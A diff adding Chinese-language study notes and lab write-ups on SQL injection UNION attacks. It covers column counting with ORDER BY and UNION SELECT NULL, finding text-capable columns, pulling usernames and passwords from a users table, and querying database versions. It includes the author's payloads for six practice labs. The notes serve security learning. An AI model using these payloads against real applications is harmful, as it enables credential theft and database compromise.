@@ -82,3 +82,127 @@ SELECT * FROM products
 
 ![2026_11_29_1.png](https://testingcf.jsdelivr.net/gh/Min-2233/min-2233-imag@main/2026_12_16_2.png)
 
+
+## SQL 注入 UNION 攻击（联合注入）
+如果确认了存在sqli，那么可以使用该关键字从数据库中的其他表检索数据UNION。这通常被称为 SQL 注入 UNION 攻击。
+该关键字允许您执行一个或多个额外查询，并将结果附加到原始查询中。例如：UNIONSELECT
+```sql
+SELECT a, b FROM table1 UNION SELECT c, d FROM table2
+```
+此 SQL 查询返回一个包含table1两个列的单一结果集，包含来自 a和b 的列值，以及table2中的c列和d列 。
+要让UNION查询正常工作，必须满足两个关键要求：
+- 各个查询必须返回相同数量的列。
+- 每个列中的数据类型必须在各个查询之间兼容。
+### 确定所需列数
+在执行UNION 联合注入时，有两种有效的方法可以确定原始查询返回了多少列。
+一种方法是注入一系ORDER BY列子句，并递增指定的列索引直到出现错误。例如WHERE，如果注入点是原始查询子句内的引号字符串，您需要提交：
+```sql
+' ORDER BY 1--
+' ORDER BY 2--
+' ORDER BY 3--
+etc.
+```
+这一系列有效载荷修改了原始查询，使结果按结果集中的不同列排序。子句中的列可以通过其索引指定，因此无需知道任何列的名称。当指定的列索引超过结果集中的实际列数时，数据库会返回错误，例如：ORDER BY
+```
+The ORDER BY position number 3 is out of range of the number of items in the select list.
+```
+第二种方法涉及提交一系列有效载荷，UNION SELECT指定不同数量的空值：
+```sql
+' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--
+etc.
+```
+如果空值的数量与列数不匹配，数据库会返回错误，例如：
+```
+All queries combined using a UNION, INTERSECT or EXCEPT operator must have an equal number of expressions in their target lists.
+```
+### 例题1：SQL 注入 UNION 攻击，确定查询返回的列数
+这题只是让我找出这个表有多少列，所以用order by 和union select NULL可以测出来
+2026_12_19_1
+2026_12_19_2
+## 数据库专用语法
+在 Oracle（甲骨文） 上，每次SELECT查询都必须使用FROM该关键字并指定一个有效的表。Oracle 上有一个名为dual的内置表，可以用于这个目的。所以在 Oracle 上注入的查询需要看起来像：
+```sql
+' UNION SELECT NULL FROM DUAL--
+```
+所描述的有效载荷使用双破折号注释序列，在注入点之后对原始查询的剩余部分进行注释。在 MySQL 中，双破折号序列后必须跟一个空格。或者，也可以使用哈希字符来标识评论。--#
+有关数据库特定语法的更多细节，请参见 SQL 注入速查表（文章结尾）。
+## 查找具有实用数据类型的列
+SQL 注入 UNION 攻击使您能够从注入查询中获取结果。你想要检索的有趣数据通常是字符串形式。这意味着您需要在原始查询结果中找到一个或多个列，其数据类型为字符串数据或与字符串数据兼容。
+确定所需列数后，您可以探测每个列，测试其是否能保存字符串数据。您可以提交一系列负载，这些负载依次为每一列输入字符串值。例如UNION SELECT，如果查询返回四列，您需要提交：
+```sql
+' UNION SELECT 'a',NULL,NULL,NULL--
+' UNION SELECT NULL,'a',NULL,NULL--
+' UNION SELECT NULL,NULL,'a',NULL--
+' UNION SELECT NULL,NULL,NULL,'a'--
+```
+如果列数据类型与字符串数据不兼容，注入的查询将导致数据库错误，例如：
+```
+Conversion failed when converting the varchar value 'a' to data type int.
+```
+如果没有发生错误，且应用程序响应包含包括注入字符串值在内的额外内容，那么相关列适合用于检索字符串数据。
+### 例题2：SQL 注入 UNION 攻击，查找包含文本的列
+该题目让我们用指定的文本测试出回显位，该指定文本叫pxu8VQ。所以用该方法一个个试就可以了' UNION SELECT 'a',NULL,NULL,NULL--
+2026_12_19_3
+## 使用UNION联合注入获取有数据库中的数据
+当你确定了原始查询返回的列数，并找到哪些列可以回显数据时，你就可以检索到数据库的数据了。
+假设：
+- 原始查询返回两列，这两个列都可以存储字符串数据。
+- 注入点是子句内引号的WHERE字符串。
+- 数据库包含一个名为users的表，列为username和password
+在此示例中，可以通过提交输入来检索users表的内容：
+```sql
+' UNION SELECT username, password FROM users--
+```
+为了执行此攻击，你需要知道users有一个名为username和password的两列的表被调用。没有这些信息，你只能猜测这些表和列的名称。所有现代数据库都提供了检查数据库结构并确定其包含哪些表和列的方法。
+### 例题3：SQL 注入 UNION 攻击，从其他表检索数据
+该题目让我们获取administrator这个账号的密码，且给我提供了列名，表名，所以我们就不用去查找了。直接查找当前表的两个列的数据即可，'union+select+username,password+from+users+--+
+2026_12_19_4
+## 在单一列中检索多个值
+在某些情况下，前一个示例中的查询可能只返回单一列。
+可以通过将多个值串接在一起，在该单一列中同时检索多个值。你可以包含分隔符，以便区分合并后的值。例如，在 Oracle 上，你可以提交以下输入：
+```sql
+' UNION SELECT username || '~' || password FROM users--
+```
+查询结果包含所有用户名和密码，例如：
+```
+...
+administrator~s3cure
+wiener~peter
+carlos~montoya
+...
+```
+### 例题4：SQL 注入 UNION 攻击，在单一列中检索多个值
+这题让我们在一个查询中查到两个列的值，用这个方法' UNION SELECT username || '~' || password FROM users--
+2026_12_19_5
+## 在 SQL 注入攻击中检查数据库
+要利用 SQL 注入漏洞，通常需要查找有关数据库的信息。这包括：
+- 数据库软件的类型和版本。
+- 数据库中包含的表和列。
+### 查询数据库类型和版本
+你可以通过注入特定提供者的查询来确定数据库类型和版本，看看其中一个是否有效
+以下是一些用于确定某些流行数据库类型数据库版本的查询：
+| 数据库类型 | 查询 |
+| --- | --- |
+| Microsoft，MySQL | `SELECT @@version` |
+| Oracle | `SELECT * FROM v$version` |
+| PostgreSQL | `SELECT version()` |
+例如UNION，你可以使用以下输入的攻击：
+```sql
+' UNION SELECT @@version--
+```
+这可能会返回以下输出。在这种情况下，您可以确认数据库为 Microsoft SQL Server，并查看所使用的版本：
+```
+Microsoft SQL Server 2016 (SP2) (KB4052908) - 13.0.5026.0 (X64)
+Mar 18 2018 09:11:49
+Copyright (c) Microsoft Corporation
+Standard Edition (64-bit) on Windows Server 2016 Standard 10.0 <X64> (Build 14393: ) (Hypervisor)
+```
+### 例题5：SQL 注入攻击，在 Oracle 上查询数据库类型和版本
+该题让我们查找该数据库的版本，我们使用v$version来查找，但我们得先确认有多少列，用该方法'+UNION+SELECT+'abc','def'+FROM+dual-- 然后用'+UNION+SELECT+BANNER,+NULL+FROM+v$version--即可显示数据库版本
+2026_12_19_6
+### 例题6：SQL 注入攻击，在 MySQL 和 Microsoft 上查询数据库类型和版本
+原理和例题5差不多，但用'union+select+NULL,NULL+--+测出多少列，再用'union+select+@@version,version()+--+显示版本
+2026_12_19_7
+
